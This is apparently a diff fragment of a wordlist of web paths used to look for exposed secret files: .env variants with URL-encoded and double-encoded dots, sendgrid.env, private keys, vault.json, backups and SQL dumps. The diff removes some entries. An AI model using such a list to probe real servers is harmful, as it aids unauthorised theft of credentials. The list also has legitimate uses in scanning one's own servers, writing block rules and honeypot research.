@@ -6831,8 +6845,6 @@ prestashop/app/config/parameters.php
 privacy.php/.env
 private.txt
 private/%2eenv
-private/private/.env
-private/sendgrid.env
 pro/%252eenv
 pro/%2eenv
 proc/%2eenv
@@ -6847,8 +6859,6 @@ production/%2eenv
 profiles/%2eenv
 profiles/.env
 project/%2eenv
-project/project/.env
-project/sendgrid.env
 project/settings/production.py
 projects.zip
 proxy/%2eenv
@@ -6934,13 +6944,10 @@ secrets.auto.tfvars
 secrets.txt
 secrets/%2eenv
 secrets/vault.json
-secure/private/.env
 secured/phpinfo.php
 security/%2eenv
 seed.txt
 seed/.env
-sendgrid.env.example
-sendgrid.env.local
 sendgrid.json
 server-info%252ephp
 server-info%2ephp
@@ -6978,7 +6985,6 @@ settings%2ejson
 settings.tar.gz
 settings.toml
 settings.zip
-settings/.env.development
 shared/config/config.js
 site-backup.zip
 site/env
@@ -7001,7 +7007,6 @@ source.tar.gz
 source/%2eenv
 sources.zip
 soy-un-test-1793109733
-spa/.env
 spring.zip
 sql/backup.sql.gz
 sra_%7BBA195980-CD49-458b-9E23-C84EE0ADCD75%7D/
@@ -7069,7 +7074,6 @@ storage/backup.zip
 storage/logs/laravel-old.log
 storage/oauth-private.key
 storage/v1/bucket
-storagesc-junk-7f3d9x
 store/%252eenv
 streamlit/secrets.toml
 stripe/%2eenv
@@ -7098,7 +7102,6 @@ tWY8
 task/.env
 tasks/.env
 telnyx.env
-temp.env
 temp/backup.zip
 temp/site.zip
 tenant/%2eenv
@@ -7163,7 +7166,6 @@ v1/mapOverlay
 v1/pipelines
 v1/system/status
 v1/system/version
-v2/.env/backup/.env
 v2/graphql
 v2/keys/
 v2/users
@@ -7181,7 +7183,6 @@ vicidial/
 vicidial/project_auth_entries.txt
 view/all/newJob
 viewinfo.php
-vod_installer/sendgrid.env
 vonage.env
 voyage/.env
 vscode/.env
